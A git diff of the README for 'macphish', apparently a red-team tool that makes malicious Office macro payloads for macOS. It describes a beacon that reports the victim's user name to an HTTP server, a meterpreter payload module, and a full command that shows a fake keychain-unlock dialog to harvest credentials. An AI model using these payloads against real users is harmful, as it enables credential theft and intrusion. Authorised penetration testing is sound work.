@@ -1,4 +1,3 @@
-
 # beacon (Office 2011/Office 2016)
 This mode generates a simple 'beacon' payload that will signal a HTTP server. This module is useful for stats/evidence when no access to user files is required. The HTTP request will include the user name that executed the payload. We are using curl here but it is very easy to change it to nslookup, ping, dig, etc.
 
@@ -24,6 +23,8 @@ To customize the icon, title and message used in the dialog:
 For example, to use the keychain icon:
 
     ./macphish.py -lh 0xdead -a creds -t "Microsoft Word" -msg "Unlock your keychain to decrypt this file" -i "file \"Applications:Utilities:Keychain Access.app:Contents:Resources:AppIcon.icns\""
+
+For the 'creds' method, macphish can generate the Applescript script directly, in case you need to run it from a shell.
 
 # meterpreter (Office 2011/Office 2016 with limitations)
 This module generates python meterpreter payloads. In Office 2016, it will run inside the App Sandbox. 
